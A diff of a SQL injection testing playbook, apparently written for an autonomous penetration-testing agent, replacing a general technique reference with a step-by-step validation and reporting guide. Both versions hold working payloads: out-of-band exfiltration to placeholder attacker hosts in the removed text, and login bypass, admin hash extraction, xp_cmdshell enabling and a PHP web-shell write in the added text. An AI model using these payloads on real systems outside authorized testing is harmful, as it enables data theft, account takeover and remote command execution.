@@ -1,197 +1,148 @@
 ---
-name: sql-injection
-description: SQL injection testing covering union, blind, error-based, and ORM bypass techniques
+name: sql_injection
+description: SQL injection testing covering boolean differential, statistical timing, union extraction, and ORM bypasses
 ---
 
-# SQL Injection
+# SQL Injection (SQLi) Specialist Playbook
 
-SQLi remains one of the most durable and impactful vulnerability classes. Modern exploitation focuses on parser differentials, ORM/query-builder edges, JSON/XML/CTE/JSONB surfaces, out-of-band exfiltration, and subtle blind channels. Treat every string concatenation into SQL as suspect.
+SQL injection occurs when user-supplied input alters the structure of database queries. As an autonomous penetration testing agent, your goal is to discover, validate with mathematical certainty, and document exploitable SQL injection without causing service disruption or relying on ambiguous responses.
 
-## Attack Surface
+## Core Rules for the Agent
 
-**Databases**
-- Classic relational: MySQL/MariaDB, PostgreSQL, MSSQL, Oracle
-- Newer surfaces: JSON/JSONB operators, full-text/search, geospatial, window functions, CTEs, lateral joins
+1. **Never Self-Certify Ambiguous Status Codes**:
+   A `500 Internal Server Error` is NOT proof of SQL injection. It often indicates a generic unhandled exception, syntax error in a JSON parser, or network failure. You MUST prove the database executed your injected logic using a deterministic oracle.
+2. **Use Built-In Metis Verification Tools**:
+   - For **Boolean-Blind SQLi**: Use `verify_boolean_differential` to prove the 3-way truth table.
+   - For **Time-Blind SQLi**: Use `verify_timing_differential` to prove controlled delay over network jitter.
+   - For **Canary/Math Expressions**: Use `verify_canary_or_math` to confirm arithmetic evaluation.
+3. **Capture Exact HTTP Exchange IDs**:
+   Always record the Caido `request_id` from `repeat_request` for the baseline, true probe, and false probe to attach to `http_exchange_ids` when filing `create_vulnerability_report`.
 
-**Integration Paths**
-- ORMs, query builders, stored procedures
-- Search servers, reporting/exporters
+---
 
-**Input Locations**
-- Path/query/body/header/cookie
-- Mixed encodings (URL, JSON, XML, multipart)
-- Identifier vs value: table/column names (require quoting/escaping) vs literals (quotes/CAST requirements)
-- Query builders: `whereRaw`/`orderByRaw`, string templates in ORMs
-- JSON coercion or array containment operators
-- Batch/bulk endpoints and report generators that embed filters directly
+## 1. Attack Surface & Parameter Identification
 
-## Detection Channels
+Inspect all requests in Caido (`list_requests`, `view_request`) for potential injection sinks:
 
-**Error-Based**
-- Provoke type/constraint/parser errors revealing stack/version/paths
+- **Query Parameters**: Filter clauses (`?category=`, `?status=`, `?search=`, `?q=`, `?filter=`).
+- **Ordering & Pagination**: `?order_by=`, `?sort=`, `?direction=`, `?page=`, `?limit=`.
+  - *Key Nuance*: `ORDER BY` injection often cannot use `UNION` or standard boolean `AND/OR`. It requires conditional expressions: `ORDER BY (CASE WHEN (1=1) THEN title ELSE id END)`.
+- **JSON API Bodies**: REST parameters like `{"id": 1}`, `{"filter": {"status": "active"}}`, `{"sort": "created_at"}`.
+- **HTTP Headers**: `X-Forwarded-For`, `User-Agent`, `Referer`, and session cookies that are logged or queried in database tables.
+- **REST Path Slugs**: `/api/v1/products/{id}`, `/users/{id}` where routing passes the slug directly to a query builder.
 
-**Boolean-Based**
-- Pair requests differing only in predicate truth
-- Diff status/body/length/ETag
+---
 
-**Time-Based**
-- `SLEEP`/`pg_sleep`/`WAITFOR`
-- Use subselect gating to avoid global latency noise
+## 2. Detection & Validation Methodology
 
-**Out-of-Band (OAST)**
-- DNS/HTTP callbacks via DB-specific primitives
+### Step 1: Syntax & Delimiter Probing
+Test how the application handles quotation marks, escapes, and comment delimiters without breaking the application:
 
-## DBMS Primitives
+```text
+'
+"
+`
+\
+')
+")
+'))
+"))
+-- -
+#
+/*
+```
 
-### MySQL
+Observe whether the application:
+1. Returns a database error message (MySQL `syntax error near...`, PostgreSQL `syntax error at or near...`, SQLite `unrecognized token...`).
+2. Drops records or changes response length significantly.
+3. Closes strings cleanly when matched with an inline comment (`' -- -` or `' /*`).
 
-- Version/user/db: `@@version`, `database()`, `user()`, `current_user()`
-- Error-based: `extractvalue()`/`updatexml()` (older), JSON functions for error shaping
-- File IO: `LOAD_FILE()`, `SELECT ... INTO DUMPFILE/OUTFILE` (requires FILE privilege, secure_file_priv)
-- OOB/DNS: `LOAD_FILE(CONCAT('\\\\',database(),'.attacker.com\\a'))`
-- Time: `SLEEP(n)`, `BENCHMARK`
-- JSON: `JSON_EXTRACT`/`JSON_SEARCH` with crafted paths; GIS funcs sometimes leak
+### Step 2: Boolean-Blind 3-Way Differential Verification
+When no errors are reflected, test boolean logic using the **3-Way Truth Table**:
+- **Baseline ($R_0$)**: The original unmodified request (e.g. `?id=100`).
+- **True Condition ($R_{\text{true}}$)**: An injected tautology (e.g. `?id=100 AND 1=1` or `?id=100' AND '1'='1`).
+- **False Condition ($R_{\text{false}}$)**: An injected contradiction (e.g. `?id=100 AND 1=2` or `?id=100' AND '1'='2`).
 
-### PostgreSQL
+**Deterministic Criteria**:
+- $R_0$ and $R_{\text{true}}$ return identical or nearly identical content (similarity $> 0.90$).
+- $R_{\text{false}}$ returns a distinctly different response (missing data, 0 records, or 404).
+- Invoke `verify_boolean_differential(baseline_response, true_response, false_response)` to mathematically certify the truth table.
 
-- Version/user/db: `version()`, `current_user`, `current_database()`
-- Error-based: raise exception via unsupported casts or division by zero; `xpath()` errors in xml2
-- OOB: `COPY (program ...)` or dblink/foreign data wrappers (when enabled); http extensions
-- Time: `pg_sleep(n)`
-- Files: `COPY table TO/FROM '/path'` (requires superuser), `lo_import`/`lo_export`
-- JSON/JSONB: operators `->`, `->>`, `@>`, `?|` with lateral/CTE for blind extraction
+### Step 3: Statistical Time-Based Delay Verification
+When boolean responses are identical or opaque, test sleep primitives:
 
-### MSSQL
+- **MySQL / MariaDB**: `' AND (SELECT 1 FROM (SELECT SLEEP(5))x)-- -` or `1 AND SLEEP(5)`
+- **PostgreSQL**: `' AND (SELECT 1 FROM (SELECT pg_sleep(5))x)-- -` or `1; SELECT pg_sleep(5)--`
+- **MSSQL**: `'; WAITFOR DELAY '0:0:5'--` or `' AND 1=(SELECT 1 FROM sys.objects WHERE 1=1 AND WAITFOR DELAY '0:0:5')--`
+- **SQLite**: `' AND 1=(SELECT 1 FROM (SELECT 1) WHERE (SELECT 1 FROM (SELECT count(*) FROM (SELECT 1 UNION SELECT 2 UNION SELECT 3) x, (SELECT 1 UNION SELECT 2 UNION SELECT 3) y, (SELECT 1 UNION SELECT 2 UNION SELECT 3) z))>0)--` or custom recursive CTE delays.
 
-- Version/db/user: `@@version`, `db_name()`, `system_user`, `user_name()`
-- OOB/DNS: `xp_dirtree`, `xp_fileexist`; HTTP via OLE automation (`sp_OACreate`) if enabled
-- Exec: `xp_cmdshell` (often disabled), `OPENROWSET`/`OPENDATASOURCE`
-- Time: `WAITFOR DELAY '0:0:5'`; heavy functions cause measurable delays
-- Error-based: convert/parse, divide by zero, `FOR XML PATH` leaks
+**Timing Protocol**:
+1. Measure baseline latency across 3 requests to establish mean ($\mu$) and standard deviation ($\sigma$).
+2. Send an injected payload requesting a 5-second delay.
+3. Verify elapsed time is $\ge 5.0$ seconds ($t \ge \mu + 4.5\text{s}$).
+4. Send an injected control payload with `SLEEP(0)` and verify elapsed time reverts to baseline ($\le \mu + \sigma$).
+5. Invoke `verify_timing_differential` to confirm the statistical delay.
 
-### Oracle
+### Step 4: UNION-Based Data Extraction
+When data is reflected in the response:
 
-- Version/db/user: banner from `v$version`, `ora_database_name`, `user`
-- OOB: `UTL_HTTP`/`DBMS_LDAP`/`UTL_INADDR`/`HTTPURITYPE` (permissions dependent)
-- Time: `dbms_lock.sleep(n)`
-- Error-based: `to_number`/`to_date` conversions, `XMLType`
-- File: `UTL_FILE` with directory objects (privileged)
+1. **Determine Column Count**:
+   - `ORDER BY 1-- -`, `ORDER BY 2-- -`, ..., until an error occurs at column $N+1$.
+   - Or `UNION SELECT NULL-- -`, `UNION SELECT NULL,NULL-- -`, etc.
+2. **Determine Column Types**:
+   - Replace `NULL` with strings (`'test_string'`) or numbers (`12345`) one column at a time until the reflected page renders the injected literal without type cast errors.
+3. **Extract Database Metadata**:
+   - **MySQL**: `UNION SELECT NULL, CONCAT('METIS:', version(), ':', user(), ':', database()), NULL-- -`
+   - **PostgreSQL**: `UNION SELECT NULL, 'METIS:' || version() || ':' || current_user, NULL-- -`
+   - **MSSQL**: `UNION SELECT NULL, 'METIS:' + @@version + ':' + db_name(), NULL-- -`
+   - **SQLite**: `UNION SELECT NULL, 'METIS:' || sqlite_version(), NULL-- -`
 
-## Key Vulnerabilities
+---
 
-### UNION-Based Extraction
+## 3. Modern ORM & Framework Edge Cases
 
-- Determine column count and types via `ORDER BY n` and `UNION SELECT null,...`
-- Align types with `CAST`/`CONVERT`; coerce to text/json for rendering
-- When UNION is filtered, switch to error-based or blind channels
+Modern web stacks rarely write raw SQL from scratch, but frequently expose critical flaws in ORM query builders:
 
-### Blind Extraction
+1. **Django ORM**:
+   - `.extra(select={'custom': '... %s' % user_input})`
+   - `.raw("SELECT * FROM table WHERE col = " + user_input)`
+   - Model ordering via unvalidated user input: `.order_by(request.GET['sort'])`
+2. **Prisma (Node.js)**:
+   - `prisma.$queryRawUnsafe(`SELECT * FROM "User" WHERE email = '${email}'`)`
+3. **Sequelize (Node.js)**:
+   - `sequelize.literal("...")` used in `order` or `attributes` arrays.
+   - Operators with unescaped keys in JSON queries.
+4. **SQLAlchemy (Python)**:
+   - `session.execute(text(f"SELECT * FROM users WHERE username = '{username}'"))`
+5. **TypeORM (TypeScript)**:
+   - `.where("user.name = " + name)` instead of parameter bindings (`:name`).
 
-- Branch on single-bit predicates using `SUBSTRING`/`ASCII`, `LEFT`/`RIGHT`, or JSON/array operators
-- Binary search on character space for fewer requests
-- Encode outputs (hex/base64) to normalize
-- Gate delays inside subqueries to reduce noise: `AND (SELECT CASE WHEN (predicate) THEN pg_sleep(0.5) ELSE 0 END)`
+---
 
-### Out-of-Band
+## 4. Exploitation & Chaining
 
-- Prefer OAST to minimize noise and bypass strict response paths
-- Embed data in DNS labels or HTTP query params
-- MSSQL: `xp_dirtree \\\\<data>.attacker.tld\\a`
-- Oracle: `UTL_HTTP.REQUEST('http://<data>.attacker')`
-- MySQL: `LOAD_FILE` with UNC path
+1. **Authentication Bypass (Critical)**:
+   - In login forms: `' OR 1=1-- -` or `admin'-- -` or `' OR '1'='1`.
+   - Replay request via Caido; verify authentication cookie (`Set-Cookie`) or JWT is returned.
+2. **Administrative Account Takeover (Critical)**:
+   - Extract hashed administrator passwords or reset tokens via UNION or Boolean-blind extraction:
+     `UNION SELECT id, password_hash, email FROM users WHERE is_admin=1-- -`.
+3. **RCE Escalation (Critical)**:
+   - **MSSQL**: Check if `xp_cmdshell` can be enabled (`EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';`).
+   - **PostgreSQL**: Exploit `COPY ... FROM PROGRAM 'cmd'` if superuser.
+   - **MySQL**: Write web shell via `SELECT '<?php system($_GET[\"cmd\"]); ?>' INTO OUTFILE '/var/www/html/shell.php'-- -` if `secure_file_priv` is empty.
 
-### Write Primitives
+---
 
-- Auth bypass: inject OR-based tautologies or subselects into login checks
-- Privilege changes: update role/plan/feature flags when UPDATE is injectable
-- File write: `INTO OUTFILE`/`DUMPFILE`, `COPY TO`, `xp_cmdshell` redirection
-- Job/proc abuse: schedule tasks or create procedures/functions when permissions allow
+## 5. Verification Checklist Before Reporting
 
-### ORM and Query Builders
+Before calling `create_vulnerability_report`, ensure your proof meets the highest evidentiary standard:
 
-- Dangerous APIs: `whereRaw`/`orderByRaw`, string interpolation into LIKE/IN/ORDER clauses
-- Injections via identifier quoting (table/column names) when user input is interpolated into identifiers
-- JSON containment operators exposed by ORMs (e.g., `@>` in PostgreSQL) with raw fragments
-- Parameter mismatch: partial parameterization where operators or lists remain unbound (`IN (...)`)
-
-### Uncommon Contexts
-
-- ORDER BY/GROUP BY/HAVING with `CASE WHEN` for boolean channels
-- LIMIT/OFFSET: inject into OFFSET to produce measurable timing or page shape
-- Full-text/search helpers: `MATCH AGAINST`, `to_tsvector`/`to_tsquery` with payload mixing
-- XML/JSON functions: error generation via malformed documents/paths
-
-## Bypass Techniques
-
-**Whitespace/Spacing**
-- `/**/`, `/**/!00000`, comments, newlines, tabs
-- `0xe3 0x80 0x80` (ideographic space)
-
-**Keyword Splitting**
-- `UN/**/ION`, `U%4eION`, backticks/quotes, case folding
-
-**Numeric Tricks**
-- Scientific notation, signed/unsigned, hex (`0x61646d696e`)
-
-**Encodings**
-- Double URL encoding, mixed Unicode normalizations (NFKC/NFD)
-- `char()`/`CONCAT_ws` to build tokens
-
-**Clause Relocation**
-- Subselects, derived tables, CTEs (`WITH`), lateral joins to hide payload shape
-
-## Testing Methodology
-
-1. **Identify query shape** - SELECT/INSERT/UPDATE/DELETE, presence of WHERE/ORDER/GROUP/LIMIT/OFFSET
-2. **Determine input influence** - User input in identifiers vs values
-3. **Confirm injection class** - Reflective errors, boolean diffs, timing, or out-of-band callbacks
-4. **Choose quietest oracle** - Prefer error-based or boolean over noisy time-based
-5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, time-based, or OAST/DNS
-6. **Pivot to metadata** - version, current user, database name
-7. **Target high-value tables** - auth bypass, role changes, filesystem access if feasible
-
-## Validation
-
-1. Show a reliable oracle (error/boolean/time/OAST) and prove control by toggling predicates
-2. Extract verifiable metadata (version, current user, database name) using the established channel
-3. Retrieve or modify a non-trivial target (table rows, role flag) within legal scope
-4. Provide reproducible requests that differ only in the injected fragment
-5. Where applicable, demonstrate defense-in-depth bypass (WAF on, still exploitable via variant)
-
-## Minimum Proof
-
-- The database executing attacker SQL beyond an error: extracted data (a value only the DB could return), or a boolean/time oracle with a clean differential against a control request
-- For time-based injection: two runs of the same request — payload and control — with the timing difference shown and repeatable
-- For writes (where in-scope and authorized): the modified state read back from the database or the application
-- An error message, a WAF block, or "the same class worked elsewhere" is a lead, not proof
-
-## False Positives
-
-- Generic errors unrelated to SQL parsing or constraints
-- Static response sizes due to templating rather than predicate truth
-- Artificial delays from network/CPU unrelated to injected function calls
-- Parameterized queries with no string concatenation, verified by code review
-
-## Impact
-
-- Direct data exfiltration and privacy/regulatory exposure
-- Authentication and authorization bypass via manipulated predicates
-- Server-side file access or command execution (platform/privilege dependent)
-- Persistent supply-chain impact via modified data, jobs, or procedures
-
-## Pro Tips
-
-1. Pick the quietest reliable oracle first; avoid noisy long sleeps
-2. Normalize responses (length/ETag/digest) to reduce variance when diffing
-3. Aim for metadata then jump directly to business-critical tables; minimize lateral noise
-4. When UNION fails, switch to error- or blind-based bit extraction; prefer OAST when available
-5. Treat ORMs as thin wrappers: raw fragments often slip through; audit `whereRaw`/`orderByRaw`
-6. Use CTEs/derived tables to smuggle expressions when filters block SELECT directly
-7. Exploit JSON/JSONB operators in Postgres and JSON functions in MySQL for side channels
-8. Keep payloads portable; maintain DBMS-specific dictionaries for functions and types
-9. Validate mitigations with negative tests and code review; parameterize operators/lists correctly
-10. Document exact query shapes; defenses must match how the query is constructed, not assumptions
-
-## Summary
-
-Modern SQLi succeeds where authorization and query construction drift from assumptions. Bind parameters everywhere, avoid dynamic identifiers, and validate at the exact boundary where user input meets SQL.
+- [ ] **Working PoC**: Provide the exact, reproducible curl command or Caido HTTP exchange with complete payload.
+- [ ] **Deterministic Proof**: Provide clear evidence:
+  - Extracted database banner / user (`version()`, `database()`).
+  - OR statistical timing logs (e.g. baseline: 0.12s, Sleep(5): 5.14s, Sleep(0): 0.11s).
+  - OR 3-way boolean diff showing matching True and diverging False responses.
+- [ ] **Attacker Reachability**: The affected parameter must be reachable in the target environment.
+- [ ] **HTTP Exchange IDs**: Attach Caido exchange IDs (`http_exchange_ids=[...]`).
+- [ ] **CWE Tagging**: Set `cwe="CWE-89"`.
